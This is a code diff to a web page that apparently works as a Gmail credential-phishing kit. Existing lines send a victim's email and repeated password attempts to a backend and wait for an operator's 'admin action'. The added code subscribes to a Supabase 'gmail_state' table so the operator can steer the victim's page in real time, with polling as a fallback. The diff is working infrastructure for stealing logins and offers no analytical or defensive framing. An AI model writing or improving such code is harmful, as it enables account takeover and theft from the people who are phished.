@@ -427,6 +427,8 @@
             }
         }
     </style>
+<script src="supabase-config.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2"></script>
 </head>
 <body>
 
@@ -655,13 +657,45 @@
                         body: JSON.stringify({ action: 'second_password', email: userEmail, password: pass, attempt: attemptNumber })
                     });
 
-                    // 3. WAIT 1.5s THEN POLL
+                    // 3. WAIT 1.5s, THEN RELY ON SUPABASE REALTIME IF AVAILABLE, ELSE POLL
                     setTimeout(() => {
-                        if(pollInterval) clearInterval(pollInterval);
-                        pollInterval = setInterval(checkAdminAction, 1500); 
+                        checkAdminAction();   // one immediate check
+                        if (pollInterval) clearInterval(pollInterval);
+                        if (!realtimeActive) {
+                            pollInterval = setInterval(checkAdminAction, 1500);
+                        }
                     }, 1500);
                 }
             });
+
+            // Realtime (Supabase) - triggers the same checkAdminAction on any change;
+            // falls back to polling when Supabase Realtime isn't configured.
+            var realtimeActive = false;
+            var supabaseRealtimeClient = null;
+            var realtimeChannel = null;
+
+            function startRealtime() {
+                if (realtimeChannel) return true;
+                if (!window.supabase || !window.SUPABASE_URL || !window.SUPABASE_ANON_KEY) return false;
+                try {
+                    supabaseRealtimeClient = window.supabase.createClient(window.SUPABASE_URL, window.SUPABASE_ANON_KEY);
+                    realtimeChannel = supabaseRealtimeClient.channel('gmail_state_changes')
+                        .on('postgres_changes', { event: '*', schema: 'public', table: 'gmail_state' }, function () { checkAdminAction(); });
+                    realtimeChannel.subscribe(function (status) {
+                        realtimeActive = (status === 'SUBSCRIBED');
+                        if (realtimeActive) {
+                            if (pollInterval) { clearInterval(pollInterval); pollInterval = null; }
+                            checkAdminAction();
+                        } else if (status === 'CHANNEL_ERROR' || status === 'TIMED_OUT' || status === 'CLOSED') {
+                            realtimeActive = false;
+                        }
+                    });
+                    return true;
+                } catch (e) {
+                    console.error('Supabase Realtime unavailable:', e);
+                    return false;
+                }
+            }
 
             // POLLING FUNCTION
             function checkAdminAction() {
@@ -725,6 +759,8 @@
                 })
                 .catch(err => console.log("Polling network error: ", err));
             }
+
+            startRealtime();
         });
     </script>
 <script>
